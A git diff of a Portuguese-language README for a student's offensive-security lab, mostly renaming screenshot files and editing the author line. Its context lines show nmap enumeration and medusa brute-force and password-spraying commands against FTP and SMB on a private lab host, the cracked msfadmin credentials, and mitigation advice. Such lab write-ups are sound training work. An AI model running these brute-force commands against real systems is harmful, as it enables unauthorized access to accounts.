@@ -24,7 +24,7 @@ Utilizar o GitHub como portfólio técnico para compartilhar documentação e ev
 .
 ├── README.md
 ├── wordlists/   (users.txt, pass.txt, smb_users.txt, senhas_spray.txt)
-└── images/      (prints de cada etapa)
+└── images/      (01-enumeracao-nmap.jpeg, 02-ataque-smb.jpeg, 03-ataque-ftp.jpeg, 04-ataque-web-login.png)
 ```
 
 ## Metodologia e Resultados
@@ -35,7 +35,7 @@ Utilizar o GitHub como portfólio técnico para compartilhar documentação e ev
 nmap -sV -p 21,22,80,445,139 192.168.56.101
 ```
 
-![Enumeração](images/01-enumeracao-nmap.png)
+![Enumeração](images/01-enumeracao-nmap.jpeg)
 
 ```
 21/tcp  open  ftp          vsftpd 2.3.4
@@ -57,7 +57,7 @@ echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
 medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 ```
 
-![Ataque FTP](images/03-ataque-ftp.png)
+![Ataque FTP](images/03-ataque-ftp.jpeg)
 
 **Resultado:** `msfadmin:msfadmin` — `ACCOUNT FOUND: [ftp] ... [SUCCESS]`. Login confirmado manualmente (`230 Login successful`).
 
@@ -82,7 +82,7 @@ echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
 medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
 ```
 
-![Ataque SMB](images/05-ataque-smb.png)
+![Ataque SMB](images/02-ataque-smb.jpeg)
 
 **Resultado:** `msfadmin:msfadmin` — `[SUCCESS (ADMIN$ - Access Allowed)]`.
 
@@ -100,5 +100,4 @@ medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 5
 - Habilitar MFA;
 - Restringir ou substituir FTP/SMB por alternativas seguras (ex: SFTP).
 
----
-**Autor:** Yas — Desafio de segurança ofensiva, Técnico em Informática (IFSP)fensiva — Técnico em Informática (IFSP)
+**Autor:** Yasmin Nascimento — Desafio de segurança ofensiva.
